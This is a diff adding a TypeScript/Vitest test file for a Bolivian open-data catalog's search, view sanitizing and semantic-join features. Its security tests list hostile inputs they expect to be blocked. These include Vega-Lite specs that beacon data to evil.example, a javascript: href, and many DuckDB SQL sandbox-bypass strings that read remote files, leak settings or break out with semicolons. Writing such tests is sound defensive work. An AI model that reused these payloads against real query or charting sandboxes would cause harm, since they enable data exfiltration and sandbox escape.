@@ -1,0 +1,568 @@
+import { describe, expect, it } from "vitest";
+import { CatalogSearchEngine, foldSpanish, VariableSearchEngine } from "../searchEngine";
+import {
+  decodeShareState,
+  encodeShareState,
+  extractViewSpecFromDoc,
+  isAllowedPublicL0Url,
+  isLikelyCorsFriendlyUrl,
+  sanitizeVegaLiteSpec,
+  serializeViewToOdknMarkdown,
+} from "../viewContract";
+import { validateSafeSql } from "../duckdbRuntime";
+import type { BundleSummaryRow, CatalogNodeRow, CatalogVariableRow } from "../../types/catalog";
+
+const SAMPLE_BUNDLES: BundleSummaryRow[] = [
+  {
+    bundle_slug: "bcb-semanal",
+    bundle_id: "did:web:datos.bo:bcb-semanal",
+    title: "Reservas Internacionales BCB",
+    description: "Indicadores semanales de reservas y liquidez del Banco Central de Bolivia.",
+    base_uri: "https://datos.bo/bundles/bcb-semanal",
+    did: "did:web:datos.bo:bcb-semanal",
+    concept_count: 3,
+    dataset_count: 1,
+    variable_count: 5,
+    crosswalk_count: 0,
+    verified_count: 0,
+    signed_count: 0,
+    tlp_clear_count: 3,
+    tlp_green_count: 0,
+    restricted_tier_count: 0,
+  },
+];
+
+const SAMPLE_NODES: CatalogNodeRow[] = [
+  {
+    node_key: "bcb-semanal:dataset",
+    bundle_slug: "bcb-semanal",
+    concept_id: "dataset",
+    rel_path: "dataset.md",
+    title: "Evolución de Reservas Internacionales",
+    summary: "Serie histórica semanal de divisas y oro del BCB.",
+    okf_type: "Dataset",
+    odkn_category: "data",
+    status: "active",
+    effective_tlp: "TLP:CLEAR",
+    access_rights: "PUBLIC",
+    access_tier_hint: "L0",
+    access_kinds_pipe: "tabular-descriptor",
+    auth_schemes_pipe: "",
+    has_odrl_policy: false,
+    allow_external_llm_context: true,
+    trust_tier: "discovery",
+    crypto_tier: "none",
+    crypto_verified: false,
+    origin_verified: false,
+    primary_signer_role: null,
+    primary_signer_subject: null,
+    is_stale: false,
+    drift_status: "none",
+    primary_media_type: "text/csv",
+    temporal_start: "2015-01-01",
+    temporal_end: null,
+    periodicity: "P1W",
+    bbox_west: null,
+    bbox_south: null,
+    bbox_east: null,
+    bbox_north: null,
+    tags_pipe: "economia|reservas",
+    doc_pack: "packs/docs-bcb-semanal-000.json",
+    preview_pack: null,
+  },
+  {
+    node_key: "bcb-semanal:views/evolucion_rin",
+    bundle_slug: "bcb-semanal",
+    concept_id: "views/evolucion_rin",
+    rel_path: "views/evolucion_rin.md",
+    title: "Vista Reservas BCB",
+    summary: "Gráfica semanal de evolución de RIN.",
+    okf_type: "View",
+    odkn_category: "computation",
+    status: "active",
+    effective_tlp: "TLP:CLEAR",
+    access_rights: "PUBLIC",
+    access_tier_hint: "L0",
+    access_kinds_pipe: "",
+    auth_schemes_pipe: "",
+    has_odrl_policy: false,
+    allow_external_llm_context: true,
+    trust_tier: "discovery",
+    crypto_tier: "none",
+    crypto_verified: false,
+    origin_verified: false,
+    primary_signer_role: null,
+    primary_signer_subject: null,
+    is_stale: false,
+    drift_status: "none",
+    primary_media_type: null,
+    temporal_start: null,
+    temporal_end: null,
+    periodicity: null,
+    bbox_west: null,
+    bbox_south: null,
+    bbox_east: null,
+    bbox_north: null,
+    tags_pipe: "bcb|economia",
+    doc_pack: "packs/docs-bcb-semanal-000.json",
+    preview_pack: null,
+  },
+];
+
+describe("CatalogSearchEngine (Spanish Typesense-like search + facets)", () => {
+  it("folds Spanish diacritics and searches across bundles and concepts with type facets", () => {
+    expect(foldSpanish("Evolución Económica Ñ")).toBe("evolucion economica n");
+    const engine = new CatalogSearchEngine(SAMPLE_BUNDLES, SAMPLE_NODES);
+
+    const res = engine.search("evolucion");
+    expect(res.total).toBe(2);
+    expect(res.facets.entity_type["Dataset"]).toBe(1);
+    expect(res.facets.entity_type["View"]).toBe(1);
+
+    const onlyViews = engine.search("evolucion", { entityType: "View" });
+    expect(onlyViews.total).toBe(1);
+    expect(onlyViews.hits[0].entity_type).toBe("View");
+
+    const bundleHit = engine.search("liquidez", { entityType: "Bundle" });
+    expect(bundleHit.total).toBe(1);
+    expect(bundleHit.hits[0].kind).toBe("bundle");
+  });
+
+  it("filters global variables by classification link", () => {
+    const vars: CatalogVariableRow[] = [
+      {
+        variable_row_key: "k1",
+        bundle_slug: "bo-mortalidad",
+        owner_node_key: "bo-mortalidad:dataset",
+        owner_concept_id: "dataset",
+        contract_path: "datapackage.yaml",
+        contract_standard: "tableschema/datapackage",
+        resource_name: "mortalidad",
+        field_name: "cod_ine",
+        field_type: "string",
+        required: true,
+        title: "Código Municipal INE",
+        description: "Código DPA municipal",
+        variable_node_key: "bo-mortalidad:variables/cod_ine",
+        classification_node_key: "ine-dpa:municipios",
+        effective_tlp: "TLP:CLEAR",
+      },
+    ];
+    const ve = new VariableSearchEngine(vars);
+    expect(ve.search("codigo", { onlyClassified: true })).toHaveLength(1);
+    expect(ve.search("codigo", { bundleSlug: "bcb-semanal" })).toHaveLength(0);
+  });
+});
+
+describe("viewContract security & round-trip", () => {
+  it("blocks localhost, non-HTTPS, and non-catalog URLs", () => {
+    const allowed = new Set(["https://raw.githubusercontent.com/mauforonda/bcb_semanal/master/reservas.csv"]);
+    expect(isAllowedPublicL0Url("https://raw.githubusercontent.com/mauforonda/bcb_semanal/master/reservas.csv", allowed)).toBe(true);
+    expect(isAllowedPublicL0Url("http://127.0.0.1:8080/secret.csv", allowed)).toBe(false);
+    expect(isAllowedPublicL0Url("https://evil.example/data.csv", allowed)).toBe(false);
+  });
+
+  it("strips data.url, datasets, and href channels recursively across nested Vega-Lite specs", () => {
+    const { spec, error } = sanitizeVegaLiteSpec(
+      JSON.stringify({
+        data: { url: "https://evil.example/beacon.json" },
+        datasets: { secret: [{ x: 1 }] },
+        layer: [
+          {
+            data: { url: "https://evil.example/layer.json" },
+            mark: { type: "bar", href: "javascript:alert(1)" },
+            encoding: {
+              x: { field: "a", type: "nominal" },
+              href: { field: "link" },
+            },
+          },
+        ],
+        transform: [{ lookup: "id", from: { data: { url: "https://evil.example/lu.csv" }, key: "id" } }],
+      })
+    );
+    expect(error).toBeNull();
+    expect(spec?.data).toEqual({ name: "table" });
+    expect(spec?.datasets).toBeUndefined();
+    const layer0 = (spec?.layer as Record<string, unknown>[])[0];
+    expect((layer0.data as Record<string, unknown>).url).toBeUndefined();
+    expect((layer0.mark as Record<string, unknown>).href).toBeUndefined();
+    expect((layer0.encoding as Record<string, unknown>).href).toBeUndefined();
+    const tr0 = (spec?.transform as Record<string, unknown>[])[0];
+    expect(((tr0.from as Record<string, unknown>).data as Record<string, unknown>).url).toBeUndefined();
+
+    // Block mark: "image" and strip encoding.url / mark.url anywhere
+    const imgBlocked = sanitizeVegaLiteSpec(
+      JSON.stringify({
+        mark: "image",
+        encoding: { url: { expr: "'https://evil.example/?d=' + datum.x" } },
+      })
+    );
+    expect(imgBlocked.spec).toBeNull();
+    expect(imgBlocked.error).toContain("image");
+
+    const imgObjBlocked = sanitizeVegaLiteSpec(
+      JSON.stringify({
+        layer: [{ mark: { type: "image", url: "https://evil.example/p.png" } }],
+      })
+    );
+    expect(imgObjBlocked.spec).toBeNull();
+    expect(imgObjBlocked.error).toContain("image");
+  });
+
+  it("detects .zip with query parameters in isLikelyCorsFriendlyUrl", () => {
+    expect(isLikelyCorsFriendlyUrl("https://raw.githubusercontent.com/org/repo/main/a.zip?dl=1").ok).toBe(false);
+    expect(isLikelyCorsFriendlyUrl("https://raw.githubusercontent.com/org/repo/main/a.parquet").ok).toBe(true);
+  });
+
+  it("serializes ODKN View Markdown and round-trips compressed share URLs including join metadata", async () => {
+    const view = {
+      title: "Vista BCB",
+      description: "Resumen semanal",
+      sourceNodeKey: "bcb-semanal:dataset",
+      joinNodeKey: "ine-dpa:departamentos",
+      joinOn: "ine-dpa:departamentos",
+      sql: "SELECT * FROM dataset LIMIT 10;",
+      vegaLite: '{"mark":"line"}',
+      geojson: "",
+      sourceUrl: "",
+    };
+    const md = serializeViewToOdknMarkdown(view);
+    expect(md).toContain("type: View");
+    expect(md).toContain("-- source: bcb-semanal:dataset");
+    expect(md).toContain("-- right: ine-dpa:departamentos");
+    expect(md).toContain("-- classification: ine-dpa:departamentos");
+    expect(md).toContain("```vega-lite");
+
+    const extracted = extractViewSpecFromDoc(
+      {
+        title: "Vista BCB",
+        code_blocks: [
+          {
+            lang: "sql",
+            ordinal: 0,
+            code: "-- source: delitos-fiscalia:dataset (skos:closeMatch)\n-- right: ine-dpa:departamentos (skos:exactMatch)\n-- classification: ine-dpa:departamentos (mode=crosswalk)\nSELECT 1;",
+          },
+        ],
+      } as unknown as DocItem,
+      "Fallback"
+    );
+    expect(extracted.sourceNodeKey).toBe("delitos-fiscalia:dataset");
+    expect(extracted.joinNodeKey).toBe("ine-dpa:departamentos");
+    expect(extracted.joinOn).toBe("ine-dpa:departamentos");
+
+    const encoded = await encodeShareState(view);
+    const decoded = await decodeShareState(encoded);
+    expect(decoded.title).toBe("Vista BCB");
+    expect(decoded.sql).toBe(view.sql);
+    expect(decoded.joinNodeKey).toBe("ine-dpa:departamentos");
+    expect(decoded.joinOn).toBe("ine-dpa:departamentos");
+  });
+
+  it("blocks DuckDB SQL sandbox bypasses while preserving -- inside string literals & CTEs", () => {
+    const allowed = new Set(["dataset", "ine_dpa", "delitos_fiscalia", "cw_left"]);
+    expect(validateSafeSql("-- source: x\nSELECT 'N/A -- sin dato' AS note FROM dataset LIMIT 5;", allowed)).toContain(
+      "'N/A -- sin dato'"
+    );
+    expect(validateSafeSql("WITH cte AS (SELECT * FROM dataset) SELECT * FROM cte", allowed)).toContain("WITH cte");
+
+    // Table functions, metadata leaks, dynamic SQL
+    expect(() => validateSafeSql("SELECT * FROM read_csv_auto('https://evil.example/x.csv')", allowed)).toThrow();
+    expect(() => validateSafeSql("SELECT * FROM read_json_auto('a.json')", allowed)).toThrow();
+    expect(() => validateSafeSql("SELECT * FROM parquet_scan('https://evil.example/x.parquet')", allowed)).toThrow();
+    expect(() => validateSafeSql("SELECT * FROM query('SELECT 1')", allowed)).toThrow();
+    expect(() => validateSafeSql("SELECT * FROM query_table('dataset')", allowed)).toThrow();
+    expect(() => validateSafeSql("SELECT * FROM duckdb_settings()", allowed)).toThrow();
+    expect(() => validateSafeSql("SELECT current_setting('access_mode') FROM dataset", allowed)).toThrow();
+    expect(() => validateSafeSql("SELECT * FROM sniff_csv('a.csv')", allowed)).toThrow();
+    expect(() => validateSafeSql("SELECT * FROM glob('*')", allowed)).toThrow();
+
+    // Replacement scans (direct, comma-join, double-quoted URL, dollar-quoted)
+    expect(() => validateSafeSql("SELECT * FROM 'https://evil.example/x.csv'", allowed)).toThrow();
+    expect(() => validateSafeSql("SELECT * FROM dataset, 'https://evil.example/x.csv'", allowed)).toThrow();
+    expect(() => validateSafeSql('SELECT * FROM "https://evil.example/x.csv"', allowed)).toThrow();
+    expect(() => validateSafeSql("SELECT * FROM $$https://evil.example/x.csv$$", allowed)).toThrow();
+    expect(() => validateSafeSql("SELECT * FROM unregistered_table", allowed)).toThrow();
+
+    // Valid EXTRACT/TRIM/SUBSTRING FROM expressions, scientific notation, ->/->>, nested CTEs, list/struct ON
+    expect(validateSafeSql("SELECT EXTRACT(YEAR FROM fecha), TRIM(BOTH ' ' FROM nombre) FROM dataset", allowed)).toContain("EXTRACT");
+    expect(validateSafeSql("SELECT 1e-5, col->>'k' FROM dataset WHERE val >= 2.5E+3", allowed)).toContain("1e-5");
+    expect(validateSafeSql("SELECT * FROM (WITH c AS (SELECT * FROM dataset) SELECT * FROM c) t", allowed)).toContain("WITH c");
+    expect(validateSafeSql("SELECT * FROM dataset a JOIN ine_dpa b ON a.x IN ['a', 'b']", allowed)).toContain("[ 'a' , 'b' ]");
+
+    // Round-3 P0: DuckDB TABLE / DESCRIBE / SUMMARIZE / PIVOT / UNPIVOT / SHOW & dot-member .where bypass
+    expect(() => validateSafeSql("SELECT * FROM (TABLE 'https://evil.example/x.csv')", allowed)).toThrow();
+    expect(() => validateSafeSql("WITH t AS (TABLE 'https://evil.example/x.csv') SELECT * FROM t", allowed)).toThrow();
+    expect(() => validateSafeSql("SELECT id FROM dataset UNION ALL TABLE 'https://evil.example/x.csv'", allowed)).toThrow();
+    expect(() => validateSafeSql("SELECT * FROM (DESCRIBE 'https://evil.example/x.csv')", allowed)).toThrow();
+    expect(() => validateSafeSql("SELECT * FROM (SUMMARIZE 'https://evil.example/x.csv')", allowed)).toThrow();
+    expect(() => validateSafeSql("SELECT * FROM (PIVOT 'https://evil.example/x.csv' ON a USING count(*))", allowed)).toThrow();
+    expect(() => validateSafeSql("SELECT * FROM (UNPIVOT 'https://evil.example/x.csv' ON a)", allowed)).toThrow();
+    expect(() => validateSafeSql("SELECT * FROM (SHOW ALL TABLES)", allowed)).toThrow();
+    expect(() =>
+      validateSafeSql("SELECT * FROM dataset a JOIN dataset b ON {'where': 1}.where = 1, 'https://evil.example/x.csv'", allowed)
+    ).toThrow();
+
+    // Semicolon breakout & DDL/PRAGMA
+    expect(() =>
+      validateSafeSql("SELECT * FROM dataset) AS _x; CREATE TABLE pwn AS SELECT 1; SELECT * FROM (SELECT * FROM pwn", allowed)
+    ).toThrow();
+    expect(() => validateSafeSql("PRAGMA database_list", allowed)).toThrow();
+  });
+
+  it("coerces non-string fields safely in decodeShareState", async () => {
+    const raw = btoa(JSON.stringify({ t: 123, q: ["bad"], k: "ine-dpa:departamentos" }))
+      .replace(/\+/g, "-")
+      .replace(/\//g, "_")
+      .replace(/=+$/, "");
+    const decoded = await decodeShareState(raw);
+    expect(decoded.title).toBe("Vista compartida");
+    expect(decoded.sql).toBe("");
+    expect(decoded.sourceNodeKey).toBe("ine-dpa:departamentos");
+  });
+});
+
+import {
+  buildJoinSql,
+  findJoinSuggestions,
+  resolveDistributionUrlForResource,
+} from "../semanticJoins";
+import type { CatalogEdgeRow, DocItem, PreviewItem } from "../../types/catalog";
+
+describe("semanticJoins (domain-agnostic exact, crosswalk & closeMatch guards)", () => {
+  const makeNode = (
+    node_key: string,
+    bundle_slug: string,
+    title: string,
+    okf_type = "Dataset"
+  ): CatalogNodeRow => ({
+    ...SAMPLE_NODES[0],
+    node_key,
+    bundle_slug,
+    concept_id: node_key.split(":")[1] || "dataset",
+    title,
+    okf_type,
+  });
+
+  const nodes: CatalogNodeRow[] = [
+    makeNode("ine-dpa:departamentos", "ine-dpa", "Departamentos de Bolivia", "Classification"),
+    makeNode("ine-dpa:crosswalks/nombres_a_ine", "ine-dpa", "Nombres a INE", "Crosswalk"),
+    makeNode("financial-entities:dataset", "financial-entities", "Entidades Financieras"),
+    makeNode("delitos-fiscalia:dataset", "delitos-fiscalia", "Delitos Fiscalía"),
+    makeNode("oil-stations:dataset", "oil-stations", "Estaciones de Servicio"),
+    makeNode("universities-institutes:dataset", "universities-institutes", "Universidades e Institutos"),
+  ];
+
+  const makeVar = (
+    owner_node_key: string,
+    resource_name: string,
+    field_name: string,
+    field_type: string,
+    variable_node_key: string
+  ): CatalogVariableRow => ({
+    variable_row_key: `${owner_node_key}:${field_name}`,
+    bundle_slug: owner_node_key.split(":")[0],
+    owner_node_key,
+    owner_concept_id: "dataset",
+    contract_path: "datapackage.json",
+    contract_standard: "tableschema/datapackage",
+    resource_name,
+    field_name,
+    field_type,
+    required: true,
+    title: field_name,
+    description: "",
+    variable_node_key,
+    classification_node_key: "ine-dpa:departamentos",
+    effective_tlp: "TLP:CLEAR",
+  });
+
+  const vars: CatalogVariableRow[] = [
+    makeVar("ine-dpa:departamentos", "departamentos", "codigo_ine", "string", "ine-dpa:variables/codigo_ine"),
+    makeVar("financial-entities:dataset", "financial_entities", "cod_departamento", "integer", "financial-entities:variables/cod_departamento"),
+    makeVar("delitos-fiscalia:dataset", "delitos", "hecho_departamento", "string", "delitos-fiscalia:variables/hecho_departamento"),
+    makeVar("oil-stations:dataset", "oil_stations", "id_departamento", "integer", "oil-stations:variables/id_departamento"),
+    makeVar("universities-institutes:dataset", "institutos_carreras", "DEPARTAMENTO ID", "integer", "universities-institutes:variables/departamento_id"),
+  ];
+
+  const edges: CatalogEdgeRow[] = [
+    {
+      edge_id: "e1",
+      bundle_slug: "ine-dpa",
+      source_node_key: "ine-dpa:variables/codigo_ine",
+      edge_kind: "semantic",
+      predicate: "skos:exactMatch",
+      target_kind: "internal",
+      target_node_key: "ine-dpa:departamentos",
+      target_iri: null,
+      target_label: null,
+    },
+    {
+      edge_id: "e2a",
+      bundle_slug: "financial-entities",
+      source_node_key: "financial-entities:variables/cod_departamento",
+      edge_kind: "relation",
+      predicate: "dct:conformsTo",
+      target_kind: "sibling_bundle",
+      target_node_key: "ine-dpa:departamentos",
+      target_iri: null,
+      target_label: null,
+    },
+    {
+      edge_id: "e2",
+      bundle_slug: "financial-entities",
+      source_node_key: "financial-entities:variables/cod_departamento",
+      edge_kind: "semantic",
+      predicate: "skos:exactMatch",
+      target_kind: "sibling_bundle",
+      target_node_key: "ine-dpa:departamentos",
+      target_iri: null,
+      target_label: null,
+    },
+    {
+      edge_id: "e3",
+      bundle_slug: "delitos-fiscalia",
+      source_node_key: "delitos-fiscalia:variables/hecho_departamento",
+      edge_kind: "semantic",
+      predicate: "skos:closeMatch",
+      target_kind: "sibling_bundle",
+      target_node_key: "ine-dpa:departamentos",
+      target_iri: null,
+      target_label: null,
+    },
+    {
+      edge_id: "e4",
+      bundle_slug: "oil-stations",
+      source_node_key: "oil-stations:variables/id_departamento",
+      edge_kind: "semantic",
+      predicate: "skos:closeMatch",
+      target_kind: "sibling_bundle",
+      target_node_key: "ine-dpa:departamentos",
+      target_iri: null,
+      target_label: null,
+    },
+    {
+      edge_id: "e5",
+      bundle_slug: "universities-institutes",
+      source_node_key: "universities-institutes:variables/departamento_id",
+      edge_kind: "semantic",
+      predicate: "skos:closeMatch",
+      target_kind: "sibling_bundle",
+      target_node_key: "ine-dpa:departamentos",
+      target_iri: null,
+      target_label: null,
+    },
+    {
+      edge_id: "e6",
+      bundle_slug: "ine-dpa",
+      source_node_key: "ine-dpa:crosswalks/nombres_a_ine",
+      edge_kind: "semantic",
+      predicate: "skos:related",
+      target_kind: "internal",
+      target_node_key: "ine-dpa:departamentos",
+      target_iri: null,
+      target_label: null,
+    },
+  ];
+
+  const cwPreview: PreviewItem = {
+    node_key: "ine-dpa:crosswalks/nombres_a_ine",
+    source_rel_path: "crosswalks/nombres_a_ine.csv",
+    columns: [
+      { name: "source_code", logical_type: "string" },
+      { name: "target_code", logical_type: "string" },
+      { name: "cardinality", logical_type: "string" },
+    ],
+    rows: [
+      ["LA PAZ", "02", "1:1"],
+      ["POTOSI", "05", "1:1"],
+      ["POTOSÍ", "05", "1:1"],
+    ],
+    rows_sampled: 3,
+    truncated: false,
+  };
+
+  it("classifies exact, textual crosswalk, and blocks integer closeMatch from string crosswalk", () => {
+    const cwMap = new Map<string, PreviewItem | null>([
+      ["ine-dpa:crosswalks/nombres_a_ine", cwPreview],
+    ]);
+    const suggestions = findJoinSuggestions("ine-dpa:departamentos", nodes, vars, edges, cwMap);
+    const byTarget = new Map(suggestions.map((s) => [s.targetNodeKey, s]));
+
+    expect(byTarget.get("financial-entities:dataset")?.mode).toBe("exact");
+    expect(byTarget.get("financial-entities:dataset")?.strictAllowed).toBe(true);
+
+    const delitos = byTarget.get("delitos-fiscalia:dataset");
+    expect(delitos?.mode).toBe("crosswalk");
+    expect(delitos?.strictAllowed).toBe(true);
+    expect(delitos?.crosswalkNodeKey).toBe("ine-dpa:crosswalks/nombres_a_ine");
+
+    // Integer closeMatch variables MUST stay strictAllowed: false (textual crosswalk ineligible)
+    expect(byTarget.get("oil-stations:dataset")?.mode).toBe("close_match_requires_opt_in");
+    expect(byTarget.get("oil-stations:dataset")?.strictAllowed).toBe(false);
+    expect(byTarget.get("oil-stations:dataset")?.crosswalkNodeKey).toBeNull();
+
+    const uni = byTarget.get("universities-institutes:dataset");
+    expect(uni?.mode).toBe("close_match_requires_opt_in");
+    expect(uni?.strictAllowed).toBe(false);
+    expect(uni?.targetResourceName).toBe("institutos_carreras");
+
+    // SQL generation for 2-hop Crosswalk
+    const sql = buildJoinSql(delitos!, "ine_dpa", "delitos_fiscalia");
+    expect(sql).toContain('JOIN "cw_right" cw');
+    expect(sql).toContain(
+      'UPPER(TRIM(CAST(b."hecho_departamento" AS VARCHAR))) = UPPER(TRIM(CAST(cw.source_code AS VARCHAR)))'
+    );
+
+    // Restricted Crosswalk (L2/NON_PUBLIC) MUST be skipped
+    const restrictedNodes = nodes.map((n) =>
+      n.node_key === "ine-dpa:crosswalks/nombres_a_ine"
+        ? { ...n, access_tier_hint: "L2" as const, access_rights: "NON_PUBLIC" as const }
+        : n
+    );
+    const restrictedSuggestions = findJoinSuggestions(
+      "ine-dpa:departamentos",
+      restrictedNodes,
+      vars,
+      edges,
+      cwMap
+    );
+    const delitosRestricted = restrictedSuggestions.find(
+      (s) => s.targetNodeKey === "delitos-fiscalia:dataset"
+    );
+    expect(delitosRestricted?.strictAllowed).toBe(false);
+    expect(delitosRestricted?.crosswalkNodeKey).toBeNull();
+  });
+
+  it("resolves multi-resource distribution URL matching resource_name and .parquet fallback", () => {
+    const doc = {
+      distributions: [
+        { name: "universidades", ref: "https://example.org/universidades.csv", media_type: "text/csv" },
+        { name: "institutos_carreras", ref: "https://example.org/institutos.csv", media_type: "text/csv" },
+      ],
+      access_descriptor: {
+        resources: [
+          { id: "universidades", access_kind: "tabular", distribution_ref: "https://example.org/universidades.csv" },
+          { id: "institutos_carreras", access_kind: "tabular", distribution_ref: "https://example.org/institutos.csv" },
+        ],
+      },
+    } as unknown as DocItem;
+
+    const res = resolveDistributionUrlForResource(doc, "institutos_carreras");
+    expect(res.url).toBe("https://example.org/institutos.csv");
+    expect(res.allAllowedUrls).toHaveLength(2);
+
+    const parquetDoc = {
+      distributions: [
+        {
+          name: "elecciones",
+          ref: "https://raw.githubusercontent.com/org/repo/main/elecciones.parquet",
+          media_type: "application/vnd.apache.parquet",
+        },
+      ],
+      access_descriptor: { resources: [] },
+    } as unknown as DocItem;
+    expect(resolveDistributionUrlForResource(parquetDoc, null).url).toBe(
+      "https://raw.githubusercontent.com/org/repo/main/elecciones.parquet"
+    );
+  });
+});
